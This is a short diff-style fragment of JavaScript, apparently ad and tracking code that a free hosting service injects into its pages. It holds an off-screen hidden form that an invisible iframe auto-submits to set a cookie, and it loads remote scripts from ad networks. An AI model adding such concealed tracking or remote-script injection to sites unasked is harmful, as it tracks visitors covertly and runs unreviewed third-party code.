+document.write('<form action="//hosting.miarroba.info/607f6b0b381bbc1f64fa027d62891072_cookie.php" method="POST" id="setCookie3b33696d" enctype="application/x-www-form-urlencoded" style="background:none;border:none;margin:0px;padding:0px;overflow:hidden;position:absolute;top:-10000px;left:-10000px;height:1px;width:1px;display:block;" target="tpc3b33696d"><input type="hidden" name="setcookie" value="1635110350" /><input type="hidden" name="name" value="__weslvu" /><input type="hidden" name="value" value="1635110350" /><input type="hidden" name="expire" value="1635113950" /><input type="hidden" name="path" value="/" /><input type="hidden" name="domain" value="hosting.miarroba.info" /><input type="hidden" name="secure" value="" /><input type="hidden" name="httponly" value="" /><input type="hidden" name="key" value="0c116dfbaed8be1bc821ba0852ce667f" /></form><iframe id="tpc3b33696d" name="tpc3b33696d" AllowTransparency="1" onload="if( document.getElementById(\'setCookie3b33696d\') ){document.getElementById(\'setCookie3b33696d\').submit();document.getElementById(\'setCookie3b33696d\').parentNode.removeChild(document.getElementById(\'setCookie3b33696d\'));}" frameborder="0" marginheight="0" marginwidth="0" scrolling="0" src="about:blank" style="background:none;border:none;margin:0px;padding:0px;overflow:hidden;position:absolute;top:-10000px;left:-10000px;height:1px;width:1px;display:block;"></iframe>');
+var s=document.createElement("script");var t="//des.smartclip.net/ads?type=dyn&plc=75133&elementId=5b0c003eff057c892aa2fdd1a8f132e8de5de8bd&sz=400x320&rnd="+Math.round(Math.random()*1e8);s.type="text/javascript";s.src=t;document.body.appendChild(s);
+
+(function(){
+var newscript= document.createElement('script');
+newscript.type = 'text/javascript';
+newscript.async = true;
+lz_elem = (document.getElementsByTagName('head')[0]||document.getElementsByTagName('body')[0]);
+lz_elem.appendChild(newscript);
+newscript.onload = function(ev){
+var lz_url="https://play.sunmediaads.com/red/zone.php?code=HEZRL65RXYI2&a=&pubid=&lgid="+((new Date()).getTime() % 2147483648) + Math.random();
+var lz_target = "ads_HEZRL65RXYI2";
+var lz_sync_mode=false;
+lz_loadads(lz_url ,lz_target,lz_sync_mode);
+}
+newscript.src= "https://img.sunmediaads.com/ads/lz_loader.js?ver=1.4";
+})();
+
